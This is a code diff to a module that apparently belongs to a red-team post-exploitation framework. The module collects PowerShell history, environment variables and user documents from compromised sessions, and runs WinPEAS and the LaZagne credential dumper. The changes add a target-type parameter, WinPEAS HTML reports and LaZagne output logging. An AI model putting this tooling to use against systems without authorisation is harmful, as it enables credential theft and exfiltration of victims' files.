@@ -16,8 +16,10 @@ from .base import (
     upload_overwrite, execute_long,
     parse_process_params, parse_execute_params, resolve_ppid,
     parse_shellcode_params, resolve_shellcode_pid,
+    generate_peas_report,
 )
 from .armory import get_script_path
+from ..core.database import get_db, execute_write
 
 COLLECT_EXTENSIONS = {
     ".txt", ".pdf", ".xls", ".xlsx", ".doc", ".docx",
@@ -33,7 +35,7 @@ async def collect_ps_history(op_id: str, session_id: str, params: dict):
     Uses the session's Username property to build the default path.
     If that fails, falls back to querying (Get-PSReadlineOption).HistorySavePath.
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     # Extract the bare username from DOMAIN\user or user format
@@ -102,7 +104,7 @@ async def collect_ps_history(op_id: str, session_id: str, params: dict):
 
 async def collect_env_vars(op_id: str, session_id: str, params: dict):
     """Collect environment variables via sa-env BOF or GetEnv RPC fallback."""
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     # Try sa-env BOF first
@@ -167,7 +169,7 @@ async def collect_env_vars(op_id: str, session_id: str, params: dict):
 
 async def collect_user_files(op_id: str, session_id: str, params: dict):
     """Recursively find and download interesting files from user directories."""
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     max_size = int(params.get("max_file_size_mb", 10)) * 1024 * 1024
@@ -229,7 +231,7 @@ async def _recursive_collect(session, op, path: str, max_size: int, depth: int, 
 
 async def collect_root_listing(op_id: str, session_id: str, params: dict):
     """Collect root directory listing."""
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     try:
@@ -307,7 +309,7 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
         fileanalysis: If truthy, run a separate pass with "fileanalysis searchpf" (30min timeout)
         filepath: Full path to the WinPEAS binary/shellcode on the operator machine
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     exec_method = params.get("exec_method", "execute-assembly")
@@ -396,6 +398,20 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
             size_bytes=len(combined),
         )
         op.log(f"WinPEAS Results collected ({len(combined)} bytes)")
+
+        # Generate HTML report via ParsingPeas
+        db = get_db()
+        row = db.execute(
+            "SELECT id FROM loot WHERE operation_id=? AND name='WinPEAS Results' ORDER BY id DESC LIMIT 1",
+            (op.op_id,),
+        ).fetchone()
+        if row:
+            loot_id = row["id"]
+            output_dir = str(Path(local).parent)
+            report_path = generate_peas_report(combined, output_dir, loot_id)
+            if report_path:
+                execute_write("UPDATE loot SET report_path=? WHERE id=?", (report_path, loot_id))
+                op.log("ParsingPeas HTML report generated")
     else:
         op.log("WinPEAS produced no output", level="warn")
 
@@ -507,7 +523,7 @@ async def run_lazagne(op_id: str, session_id: str, params: dict):
         filepath: Path to the LaZagne binary on the operator machine
         arguments: Arguments to pass to LaZagne (default: "all")
     """
-    op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
+    op = BaseOperation(op_id, session_id, target_type=params.get("_target_type", "session"), action_id=params.get("_action_id"))
     session = await op.get_session()
 
     filepath = params.get("filepath", "").strip()
@@ -565,6 +581,10 @@ async def run_lazagne(op_id: str, session_id: str, params: dict):
                 size_bytes=len(stdout),
             )
             op.log(f"LaZagne output collected ({len(stdout)} bytes)")
+            display = stdout[:102400]
+            if len(stdout) > 102400:
+                display += f"\n\n[... truncated, {len(stdout):,} bytes total — see Results for full output]"
+            op.log(display, level="output")
         else:
             op.log("LaZagne produced no stdout output", level="warn")
 
